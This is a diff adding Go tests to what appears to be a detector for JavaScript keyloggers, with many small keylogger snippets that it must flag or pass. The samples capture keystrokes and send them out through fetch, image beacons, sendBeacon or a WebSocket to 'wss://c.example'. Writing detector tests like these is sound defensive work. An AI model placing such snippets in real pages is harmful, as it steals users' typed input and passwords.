@@ -516,3 +516,48 @@ func TestInterproc_EventPropertyCallbacksAreReachable(t *testing.T) {
 		t.Run(name, func(t *testing.T) { mustNotDetect(t, src) })
 	}
 }
+
+func TestInterproc_GlobalObjectPropertyIsTheGlobalVariable(t *testing.T) {
+	const send = `setInterval(function(){fetch("/c?k="+window.k);},9);`
+	cases := map[string]string{
+		"window property":        `document.onkeydown=function(e){window.k+=e.key;};` + send,
+		"plain assignment":       `document.onkeydown=function(e){window.k=e.key;};` + send,
+		"logical assignment":     `document.onkeydown=function(e){window.k||=e.key;};` + send,
+		"bracket property":       `document.onkeydown=function(e){window["k"]=e.key;};` + send,
+		"other alias":            `document.onkeydown=function(e){self.k=e.key;};` + send,
+		"bare write":             `document.onkeydown=function(e){k=e.key;};` + send,
+		"bare read":              `document.onkeydown=function(e){globalThis.k=e.key;};setInterval(function(){fetch("/c?k="+k);},9);`,
+		"declared with var":      `var k="";document.onkeydown=function(e){k=e.key;};` + send,
+		"array":                  `window.k=[];document.onkeydown=function(e){window.k.push(e.key);};setInterval(function(){fetch("/c?k="+window.k.join(""));},9);`,
+		"object field":           `window.o={};document.onkeydown=function(e){window.o.k=e.key;};setInterval(function(){fetch("/c?k="+o.k);},9);`,
+		"websocket":              `window.w=new WebSocket("wss://c.example");document.onkeydown=function(e){window.w.send(e.key);};`,
+		"image":                  `document.onkeydown=function(e){window.i=new Image();window.i.src="/c?k="+e.key;};`,
+		"loop binding":           `document.onkeydown=function(e){for(window.k of [e.key]){break;}};` + send,
+		"update":                 `document.onkeydown=function(e){window.k=e.keyCode;window.k++;};` + send,
+		"inside a wrapper":       `(function(){document.onkeydown=function(e){window.k=e.key;};` + send + `})();`,
+		"replaced alias keeps":   `self={};var o=self;document.onkeydown=function(e){o.k=e.key;};setInterval(function(){fetch("/c?k="+self.k);},9);`,
+		"var is not deleted":     `var k="";document.onkeydown=function(e){k=e.key;delete window.k;};` + send,
+		"two scopes same global": `document.onkeydown=function(e){(function(){k=e.key;})();};setInterval(function(){fetch("/c?k="+k);},9);`,
+	}
+	for name, src := range cases {
+		t.Run(name, func(t *testing.T) { firstResult(t, src) })
+	}
+	clean := map[string]string{
+		"other property":      `document.onkeydown=function(e){window.k=e.key;};setInterval(function(){fetch("/c?k="+window.q);},9);`,
+		"overwritten":         `document.onkeydown=function(e){window.k=e.key;window.k="";};` + send,
+		"deleted":             `document.onkeydown=function(e){window.k=e.key;delete window.k;};` + send,
+		"lexical declaration": `let k="";document.onkeydown=function(e){k=e.key;};` + send,
+		"local of that name":  `document.onkeydown=function(e){var k=e.key;k.trim();};` + send,
+		"shadowed window":     `document.onkeydown=function(e){var window={};window.k=e.key;};` + send,
+		"comparison":          `document.onkeydown=function(e){window.k=e.key==="Enter";};` + send,
+	}
+	for name, src := range clean {
+		t.Run(name, func(t *testing.T) { mustNotDetect(t, src) })
+	}
+}
+
+func TestInterproc_BareGlobalOnPropertyIsAHandler(t *testing.T) {
+	firstResult(t, `onkeydown=function(e){fetch("/c?k="+e.key);};`)
+	firstResult(t, `var k="";onkeyup=function(e){k+=e.key;};onbeforeunload=function(){navigator.sendBeacon("/c",k);};`)
+	mustNotDetect(t, `function f(){var onkeydown;onkeydown=function(e){fetch("/c?k="+e.key);};}f();`)
+}
